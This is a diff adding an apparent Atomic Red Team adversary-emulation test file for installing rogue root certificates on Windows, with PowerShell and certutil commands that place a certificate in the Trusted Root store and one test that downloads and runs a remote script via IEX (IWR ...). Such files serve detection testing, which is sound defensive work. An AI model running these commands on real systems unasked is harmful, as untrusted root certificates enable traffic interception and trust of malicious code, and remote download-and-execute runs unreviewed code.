@@ -1,0 +1,59 @@
+technique_id: T1553.004
+name: 'Subvert Trust Controls: Install Root Certificate'
+platform: windows
+tests:
+- name: Install root CA on Windows
+  description: Creates a root CA with Powershell
+  command: '$cert = Import-Certificate -FilePath #{pfx_path} -CertStoreLocation Cert:\LocalMachine\My
+
+    Move-Item -Path $cert.PSPath -Destination "Cert:\LocalMachine\Root"
+
+    '
+  cleanup: "try {\n   $cert = Import-Certificate -FilePath #{pfx_path} -CertStoreLocation\
+    \ Cert:\\LocalMachine\\My -ErrorAction Ignore\n   Get-ChildItem Cert:\\LocalMachine\\\
+    My\\$($cert.Thumbprint) -ErrorAction Ignore | Remove-Item -ErrorAction Ignore\n\
+    \   Get-ChildItem Cert:\\LocalMachine\\Root\\$($cert.Thumbprint) -ErrorAction\
+    \ Ignore | Remove-Item -ErrorAction Ignore\n}\ncatch { }\n"
+  input_arguments:
+    pfx_path:
+      description: Path of the certificate
+      type: path
+      default: rootCA.cer
+- name: Install root CA on Windows with certutil
+  description: 'Installs a root CA certificate into the machine-wide Trusted Root
+    Certification
+
+    Authorities store using certutil -f -addstore root.'
+  command: 'certutil.exe -f -addstore root "#{root_cert_path}"
+
+    '
+  cleanup: '$rootThumb = Get-Content "$env:TEMP\T1553.004_rootCA_thumbprint.txt" -ErrorAction
+    SilentlyContinue
+
+    if ($rootThumb) { Get-ChildItem "Cert:\LocalMachine\Root\$rootThumb" -ErrorAction
+    SilentlyContinue | Remove-Item }
+
+    Remove-Item "#{root_cert_path}" -ErrorAction SilentlyContinue
+
+    Remove-Item "$env:TEMP\T1553.004_rootCA_thumbprint.txt" -ErrorAction SilentlyContinue
+
+    '
+  input_arguments:
+    root_cert_path:
+      description: Path to the root CA certificate file
+      type: path
+      default: $env:TEMP\atomic_rootCA.cer
+- name: Add Root Certificate to CurrentUser Certificate Store
+  description: 'The following native test simulates adding a generic non-malicious
+    certificate to the CurrentUser certificate store. This behavior generates a registry
+    modification that adds the cloned root CA certificate in the keys outlined in
+    the blog.
+
+    Keys will look like - \SystemCertificates\CA\Certificates or \SystemCertificates\Root\Certificates
+
+    Reference: https://posts.specterops.io/code-signing-certificate-cloning-attacks-and-defenses-6f98657fc6ec'
+  command: "IEX (IWR 'https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1553.004/src/RemoteCertTrust.ps1'\
+    \ -UseBasicParsing) \n"
+  cleanup: "Get-ChildItem -Path Cert:\\ -Recurse | Where-Object { $_.Thumbprint -eq\
+    \ '1F3D38F280635F275BE92B87CF83E40E40458400' } | remove-item \n"
+  input_arguments: {}
